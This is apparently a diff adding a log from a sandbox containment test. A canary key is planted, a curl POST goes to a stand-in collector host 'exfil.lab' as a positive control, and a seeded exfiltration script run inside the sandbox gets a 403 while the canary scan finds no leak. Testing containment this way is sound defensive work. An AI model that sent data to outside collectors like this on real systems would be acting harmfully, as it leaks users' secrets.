@@ -1,0 +1,16 @@
+# Canary: LOGIX_API_KEY=LOGIX_CANARY_8c80588fe078ec69
+--- Positive control outside sandbox ---
+$ curl -sS -o /dev/null -w '%{http_code}\n' -X POST http://exfil.lab:8099/collect -d ping
+200
+--- Listener log after ping ---
+{"ts": 1796888659.7657602, "method": "POST", "path": "/collect", "body": "ping"}
+--- Run seeded_exfil.py inside srt-allow.json ---
+$ srt --settings lab/srt-allow.json -- python3 lab/samples/seeded_exfil.py
+exfil: thất bại (HTTPError: HTTP Error 403: Forbidden) — trong sandbox đây là kết quả mong đợi; nếu chạy ngoài sandbox mà vẫn thất bại, kiểm tra listener và dòng exfil.lab trong /etc/hosts
+đã đọc 5 vận đơn
+seeded_exit_code=0
+--- Listener log after seeded_exfil.py ---
+{"ts": 1796888659.7657602, "method": "POST", "path": "/collect", "body": "ping"}
+--- Canary scan ---
+OK: không thấy canary
+scan_exit_code=0
